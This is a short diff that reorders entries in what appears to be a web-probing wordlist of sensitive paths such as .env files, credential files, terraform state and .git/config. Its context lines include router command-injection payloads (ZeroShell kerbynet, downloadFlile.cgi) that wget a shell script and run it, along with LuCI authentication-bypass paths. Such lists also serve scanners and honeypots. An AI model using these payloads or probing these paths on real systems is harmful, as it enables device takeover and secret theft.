@@ -46,8 +46,8 @@ www/.env
 secrets.json
 database.sql
 site/.env
-appsettings.json
 .well-known/security.txt
+appsettings.json
 credentials.json
 test.php
 .env.testing
@@ -64,13 +64,13 @@ settings.py
 database.yml
 client/.env
 dev/.env
+sitemap.xml
 .env.orig
 application.properties
 config.php.bak
 old/.env
 terraform.tfstate
 api/.git/config
-sitemap.xml
 web.config
 .svn/entries
 crm/.env
@@ -2057,6 +2057,7 @@ buildspec.yml
 cardea/backend/.env
 cdn/.env
 cgi-bin/luci/;stok=/locale
+cgi-bin/luci/;stok=/locale?form=country
 cgi-bin/main.pl
 ch2-mytodo/.env
 ch8-mytodo/.env
@@ -4518,7 +4519,6 @@ cgi-bin/downloadFlile.cgi?payload=`cd${IFS}/tmp;rm${IFS}wget.sh;wget${IFS}http:/
 cgi-bin/kerbynet?Action=x509view&Section=NoAuthREQ&User=&x509type='`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}zeroshell;`'
 cgi-bin/luci/
 cgi-bin/luci/;stok=/api/xqsystem/init_info
-cgi-bin/luci/;stok=/locale?form=country
 cgi-bin/luci/api/xqsystem/init_info
 cgi-bin/luci/web
 cgi-bin/mainfunction.cgi/cvmcfgupload?1=2
